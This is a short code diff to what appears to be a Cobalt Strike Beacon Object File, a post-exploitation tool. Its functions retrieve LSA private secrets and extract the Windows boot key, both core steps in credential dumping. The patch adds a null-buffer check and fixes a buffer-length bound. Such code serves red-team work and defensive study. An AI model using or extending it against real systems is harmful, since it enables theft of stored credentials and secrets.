@@ -61,7 +61,7 @@ BOOL get_lsa_secret(const wchar_t* secret_name, BYTE** out_data, int* out_len) {
     }
 
     status = ADVAPI32$LsaRetrievePrivateData(hPolicy, &lusSecretName, &pPrivateData);
-    if (status != 0 || !pPrivateData || pPrivateData->Length == 0) {
+    if (status != 0 || !pPrivateData || !pPrivateData->Buffer || pPrivateData->Length == 0) {
         if (status != 0) {
             BeaconPrintf(CALLBACK_ERROR, "LsaRetrievePrivateData failed: 0x%08x",
                          status);
@@ -86,7 +86,7 @@ BOOL get_lsa_secret(const wchar_t* secret_name, BYTE** out_data, int* out_len) {
     if (status != 0) return FALSE;
 
     status = LsaRetrievePrivateData(hPolicy, &lusSecretName, &pPrivateData);
-    if (status != 0 || !pPrivateData || pPrivateData->Length == 0) {
+    if (status != 0 || !pPrivateData || !pPrivateData->Buffer || pPrivateData->Length == 0) {
         LsaClose(hPolicy);
         return FALSE;
     }
@@ -218,8 +218,9 @@ BOOL get_boot_key(BYTE** out_key, int* out_len) {
 #endif
 
         /* Class name is a hex string — convert to bytes */
+        if (class_len > 254) class_len = 254;
         char hex_str[256];
-        for (DWORD j = 0; j < class_len && j < 255; j++) {
+        for (DWORD j = 0; j < class_len; j++) {
             hex_str[j] = (char)class_name[j];
         }
         hex_str[class_len] = 0;
